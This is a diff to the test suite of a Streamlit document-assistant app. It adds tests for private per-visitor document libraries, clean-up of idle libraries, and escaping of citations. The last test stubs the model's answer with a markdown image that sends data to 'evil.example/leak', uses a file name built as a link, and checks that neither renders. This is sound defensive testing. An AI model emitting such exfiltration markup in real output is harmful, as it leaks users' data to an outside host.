@@ -9,6 +9,7 @@ from streamlit.testing.v1 import AppTest
 
 import config
 from assistant import llm
+from assistant.libraries import LIBRARIES
 
 FIXTURES = Path(__file__).parent / "fixtures"
 APP = str(Path(__file__).parent.parent / "app.py")
@@ -19,6 +20,7 @@ def isolated(tmp_path, monkeypatch):
     monkeypatch.setattr(config, "CHROMA_DIR", tmp_path / "db")
     monkeypatch.setattr(config, "UPLOAD_DIR", tmp_path / "uploads")
     monkeypatch.setattr(config, "SAMPLES_DIR", FIXTURES)
+    monkeypatch.setattr(config, "SAVED_LIBRARY", True)   # most tests use the saved library; private ones switch it off
     monkeypatch.setattr(llm, "check_ready", lambda: None)
     monkeypatch.setattr(llm, "ollama_available", lambda: True)
     monkeypatch.setattr(llm, "chat", lambda system, user: "- Leave is 25 days [sample.docx, section: Leave Policy]")
@@ -58,7 +60,8 @@ def test_chat_answer_with_cited_sources():
     at.chat_input[0].set_value("How many leave days?").run()
     assert not at.exception
     assert "25 days" in at.chat_message[1].markdown[0].value
-    assert any("[sample.docx, section: Leave Policy]** · ✅ cited" in m.value for m in at.markdown)
+    # citations are escaped so a file name can't become a link; on screen the backslashes don't show
+    assert any("[sample.docx, section: Leave Policy]** · ✅ cited" in m.value.replace("\\", "") for m in at.markdown)
 
 
 def test_summarise_tab():
@@ -142,3 +145,63 @@ def test_the_answer_names_a_stand_in_model(monkeypatch):
     at = index_samples(start())
     at.chat_input[0].set_value("What is the notice period?").run()
     assert any("Answered by openai/gpt-oss-120b" in c.value for c in at.caption)
+
+
+# --- Private libraries (the hosted app) ---
+
+TXT = (FIXTURES / "sample.txt").read_bytes()
+
+
+def private(monkeypatch) -> None:
+    monkeypatch.setattr(config, "SAVED_LIBRARY", False)
+
+
+def upload(at: AppTest, name: str = "sample.txt", data: bytes = TXT) -> AppTest:
+    at.sidebar.file_uploader[0].set_value([(name, data, "text/plain")]).run()
+    assert not at.exception
+    return at
+
+
+def documents(at: AppTest) -> str:
+    return next(h.value for h in at.sidebar.subheader if h.value.startswith("Indexed"))
+
+
+def test_visitors_cannot_see_each_other_s_documents(monkeypatch):
+    private(monkeypatch)
+    alice, bob = upload(start()), start()
+    assert documents(alice) == "Indexed (1)" and documents(bob) == "Indexed (0)"
+    upload(bob, "other.txt", b"Bob's own notes about the budget.")
+    alice.run()
+    assert documents(alice) == "Indexed (1)" and documents(bob.run()) == "Indexed (1)"
+    assert not any("other" in m.value for m in alice.sidebar.markdown)
+    assert not config.UPLOAD_DIR.exists()                       # nothing was written to the server's disk
+
+
+def test_private_libraries_have_no_folder_button(monkeypatch):
+    private(monkeypatch)
+    at = start()
+    assert not any(b.label == "Index samples/ and uploads/" for b in at.sidebar.button)
+    assert any("Private to you" in c.value for c in at.sidebar.caption)
+
+
+def test_an_unused_library_is_deleted_and_the_visitor_told(monkeypatch):
+    private(monkeypatch)
+    alice = upload(start())
+    name = alice.session_state["library"]
+    LIBRARIES.make_idle(name)
+    start()                                                       # any other visit clears unused libraries
+    assert name not in LIBRARIES
+    alice.run()
+    assert documents(alice) == "Indexed (0)"
+    assert any("were cleared" in i.value for i in alice.sidebar.info)
+
+
+def test_names_and_answers_cannot_add_links_or_pictures(monkeypatch):
+    private(monkeypatch)
+    monkeypatch.setattr(llm, "chat_stream", lambda system, user: iter(
+        ["Leave is 25 days ![x](https://evil.example/leak?d=25) ", "[click](https://evil.example)."]))
+    at = upload(start(), "[x](https://evil.example).txt")
+    assert not any("](https://evil" in m.value for m in at.sidebar.markdown)
+    at.chat_input[0].set_value("How many leave days?").run()
+    answer = at.chat_message[1].markdown[0].value
+    assert "evil.example" not in answer and "Leave is 25 days" in answer and "click" in answer
